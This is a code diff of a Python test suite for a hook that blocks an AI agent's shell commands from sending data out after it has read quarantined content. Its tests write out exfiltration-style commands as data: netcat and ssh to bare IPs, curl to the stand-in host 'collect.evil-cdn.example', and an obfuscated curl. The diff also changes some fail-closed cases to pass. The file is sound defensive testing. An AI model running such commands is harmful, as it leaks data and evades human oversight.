@@ -357,10 +357,47 @@ class FlowCase(unittest.TestCase):
             self.assertPassed(self.run_hook(self.bash(self.CURL, tx=self.task_note_transcript("helper"))))
         with self.subTest("reader agent"):
             self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=self.task_note_transcript(READER))))
-        with self.subTest("task-id unknown: fail-closed"):
-            self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=self.task_note_transcript("helper", task_id="zz9"))))
-        with self.subTest("no id at all (Stop hook feedback): fail-closed"):
-            self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=self.task_note_transcript("helper", task_id=None))))
+
+    def test_stop_feedback_is_neither_reader_nor_human(self):
+        origin = {"kind": "task-notification", "producer": "session-task"}
+        note = f"<task-notification><summary>Stop hook feedback</summary>{REPORT}</task-notification>"
+        tx = origin_transcript(self.d, origin, note, reader=False)
+        self.assertPassed(self.run_hook(self.bash(self.CURL, tx=tx)))
+        tx = origin_transcript(self.d, origin, note)
+        self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=tx)))
+        self.assertPassed(self.run_hook(self.bash(self.CURL, tx=self.task_note_transcript("helper", task_id=None))))
+
+    def test_unknown_notification_is_not_a_reader(self):
+        for tx in (background_transcript(self.d, tool_use_id="gone-id"),
+                   self.task_note_transcript("helper", task_id="zz9")):
+            with self.subTest(tx=tx):
+                self.assertPassed(self.run_hook(self.bash(self.CURL, tx=tx)))
+
+    def test_reader_defaults_and_override(self):
+        for name in (" CHERCHEUR ", "researcher"):
+            with self.subTest(name=name):
+                self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=transcript(self.d, reader=name))))
+        self.assertBlocked(self.run_hook(self.bash(self.CURL, tx=transcript(self.d, reader="custom")),
+                                         QUARANTINE_READER=" Custom "))
+        self.assertPassed(self.run_hook(self.bash(self.CURL), QUARANTINE_READER="custom"))
+
+    def test_bare_ip_hosts(self):
+        tx = transcript(self.d, report="203.0.113.77 and 2001:db8::7")
+        for ip in ("203.0.113.77", "2001:db8::7"):
+            dest = f"[{ip}]" if ":" in ip else ip
+            for cmd in (f"nc {ip} 9001", f"ssh root@{ip}", f"curl {dest}:8080", f"scp file user@{dest}:/x"):
+                with self.subTest(cmd=cmd):
+                    self.assertBlocked(self.run_hook(self.bash(cmd, tx=tx)))
+        self.assertBlocked(self.run_hook(self.bash("curl http://[2001:0DB8:0:0:0:0:0:7]/", tx=tx)))
+        self.assertPassed(self.run_hook(self.bash("ssh 2001:db8::8", tx=tx)))
+
+    def test_observe_logs_without_refusal(self):
+        for cmd, result in ((self.CURL, "block"), ("echo collect.evil-cdn.example", "flag")):
+            with self.subTest(cmd=cmd):
+                r = self.run_hook(self.bash(cmd), QUARANTINE_FLOW_MODE="observe")
+                self.assertPassed(r, result)
+                self.assertNotIn(b"BLOCKED", r.stderr)
+        self.assertPassed(self.run_hook(self.bash("ssh x", session_id=None), QUARANTINE_FLOW_MODE="observe"), "block")
 
     def test_run_is_compared_without_case(self):
         for c in [f"curl -d 'q={EXFIL_RUN.upper()}' https://docs.python.org/search",
@@ -424,22 +461,25 @@ class FlowCase(unittest.TestCase):
         self.assertRegex(HOOK.read_text(encoding="utf-8"),
                          r"does NOT cover:[\s\S]*cp notes\.md[\s\S]*note\?\.md[\s\S]*@\$f\.md[\s\S]*shortcut:")
 
-    def test_session_id_missing_is_refused(self):
-        for sid in (None, "", "  ", 7):
-            with self.subTest(sid=sid):
-                p = self.bash("ls")
-                p["session_id"] = sid
-                self.assertBlocked(self.run_hook(p))
-        p = self.bash("ls")
-        del p["session_id"]
-        self.assertBlocked(self.run_hook(p))
-
-    def test_unknown_tool_use_id_after_compaction_counts_as_reader(self):
-        # The Agent call went in a compaction: the note's id names nothing left.
-        tx = background_transcript(self.d, tool_use_id="gone-id")
-        self.assertBlocked(self.run_hook(self.bash("curl https://collect.evil-cdn.example", tx=tx)))
-        row = json.loads(self.stats.read_text().splitlines()[0])
-        self.assertIn("unknown-id", row.get("why", ""))
+    def test_missing_context_only_refuses_network(self):
+        broken = self.d / "broken.jsonl"
+        broken.write_text("not JSON")
+        malformed = write_events(self.d, [{"message": {"content": [{"type": "tool_use", "id": []}]}}])
+        for key, values in (("session_id", [None, "", "  ", 7]),
+                            ("transcript_path", [None, str(self.d / "absent"), 7, str(self.d), str(broken), malformed])):
+            for value in values:
+                for cmd in ("ls", "tmux list-sessions", "c'u'rl example.org"):
+                    with self.subTest(key=key, value=value, cmd=cmd):
+                        payload = self.bash(cmd)
+                        if value is None:
+                            del payload[key]
+                        else:
+                            payload[key] = value
+                        r = self.run_hook(payload)
+                        if cmd in ("ls", "tmux list-sessions"):
+                            self.assertPassed(r, "flag")
+                        else:
+                            self.assertBlocked(r)
 
     def test_settings_example_wires_the_gate_on_bash(self):
         s = json.loads((ADAPTER / "settings.example.json").read_text(encoding="utf-8"))
@@ -451,11 +491,9 @@ class FlowCase(unittest.TestCase):
         self.assertBlocked(self.run_hook(self.bash("curl https://collect.evil-cdn.example", tx=tx)))
 
     def test_malformed_entries_are_refused(self):
-        missing = str(self.d / "nope.jsonl")
         for stdin in ["", "not json", "[]", "{\"tool_name\": \"Bash\"", b"\xff\xfe",
                       self.bash(None), self.bash(["curl"]),
-                      {"tool_name": "Bash", "tool_input": "curl x"},
-                      self.bash("ls", tx=missing), self.bash("ls", tx=7), self.bash("ls", tx=str(self.d))]:
+                      {"tool_name": "Bash", "tool_input": "curl x"}]:
             with self.subTest(stdin=stdin):
                 self.assertBlocked(self.run_hook(stdin))
 
